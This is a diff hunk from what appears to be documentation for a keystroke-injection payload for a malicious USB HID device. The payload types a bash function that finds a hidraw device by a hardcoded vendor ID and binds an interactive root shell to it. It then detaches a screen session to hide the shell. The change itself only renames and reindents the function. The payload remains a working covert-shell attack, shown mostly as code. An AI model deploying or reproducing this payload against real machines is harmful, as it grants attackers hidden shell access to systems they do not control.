@@ -150,20 +150,20 @@ This can be then converted into a simple payload. Running as a root user from ei
 ```bash
 STRINGLN_BLOCK
 screen
-launchstshell(){
-	RSHELL="/bin/dash"
-	HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
-	if [ ! -z "$HIDDEV" ]; then
-		echo "launching shell on /dev/$HIDDEV"
-		$RSHELL -c "$RSHELL -i < /dev/$HIDDEV > /dev/$HIDDEV 2>&1"
-	else 
-		echo "Unable to launch shell, no known device"
-	fi
+launchshell(){
+RSHELL="/bin/dash"
+HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
+    if [ ! -z "$HIDDEV" ]; then
+        echo "launching shell on /dev/$HIDDEV"
+        $RSHELL -c "$RSHELL -i < /dev/$HIDDEV > /dev/$HIDDEV 2>&1"
+    else
+        echo "Unable to launch shell, no known device"
+    fi
 }
-launchstshell
+launchshell
+END_STRINGLN
 CTRL a
 DELAY 250
 CTRL d
-END_STRINGLN
 ```
 
